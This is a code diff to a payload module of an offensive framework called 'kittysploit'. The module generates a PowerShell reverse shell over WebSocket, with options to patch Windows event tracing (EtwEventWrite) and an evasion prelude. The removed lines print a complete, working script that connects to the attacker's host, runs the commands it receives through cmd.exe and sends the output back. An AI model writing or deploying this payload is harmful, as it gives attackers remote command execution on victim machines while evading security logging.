@@ -1,6 +1,8 @@
 from kittysploit import *
 import base64
 
+from lib.c2.websocket_shell_agent import build_powershell_websocket_shell_agent
+
 
 class Module(Payload):
 
@@ -25,53 +27,13 @@ class Module(Payload):
 	patch_etw = OptBool(False, "Patch EtwEventWrite", False, True)
 
 	def _build_script(self) -> str:
-		host = str(self.lhost)
-		port = int(self.lport)
-		path = str(self.path or "/ws").strip() or "/ws"
-		if not path.startswith("/"):
-			path = "/" + path
-		scheme = "wss" if bool(self.use_ssl) else "ws"
-		url = f"{scheme}://{host}:{port}{path}"
-
-		return f"""
-$ErrorActionPreference='Stop'
-$u=[Uri]'{url}'
-$ws=New-Object Net.WebSockets.ClientWebSocket
-$cts=New-Object Threading.CancellationTokenSource
-$ws.ConnectAsync($u,$cts.Token).Wait()
-function Send-Text([string]$t){{
-  $bytes=[Text.Encoding]::UTF8.GetBytes($t)
-  $seg=New-Object ArraySegment[byte] -ArgumentList @(,$bytes)
-  $ws.SendAsync($seg,[Net.WebSockets.WebSocketMessageType]::Text,$true,$cts.Token).Wait()
-}}
-function Recv-Text(){{
-  $buf=New-Object byte[] 65536
-  $seg=New-Object ArraySegment[byte] -ArgumentList @(,$buf)
-  $ms=New-Object IO.MemoryStream
-  do {{
-    $r=$ws.ReceiveAsync($seg,$cts.Token).Result
-    $ms.Write($buf,0,$r.Count)
-  }} while(-not $r.EndOfMessage)
-  if($r.MessageType -eq [Net.WebSockets.WebSocketMessageType]::Close){{ return $null }}
-  return [Text.Encoding]::UTF8.GetString($ms.ToArray())
-}}
-Send-Text "KittySploit WebSocket shell ready`n"
-while($ws.State -eq [Net.WebSockets.WebSocketState]::Open){{
-  $cmd=Recv-Text
-  if($null -eq $cmd){{ break }}
-  $cmd=$cmd.Trim()
-  if(-not $cmd){{ continue }}
-  if($cmd -match '^(exit|quit)$'){{ break }}
-  try {{
-    $out=(cmd.exe /c $cmd 2>&1 | Out-String)
-    if(-not $out){{ $out='[empty]' }}
-  }} catch {{
-    $out='ERROR:'+$_.Exception.Message
-  }}
-  Send-Text $out
-}}
-try {{ $ws.CloseAsync([Net.WebSockets.WebSocketCloseStatus]::NormalClosure,'bye',$cts.Token).Wait() }} catch {{}}
-""".strip()
+		return build_powershell_websocket_shell_agent(
+			str(self.lhost),
+			int(self.lport),
+			path=str(self.path or "/ws"),
+			use_ssl=bool(self.use_ssl),
+			persistent=False,
+		)
 
 	def generate(self):
 		from lib.c2.stager_evasion import powershell_prelude
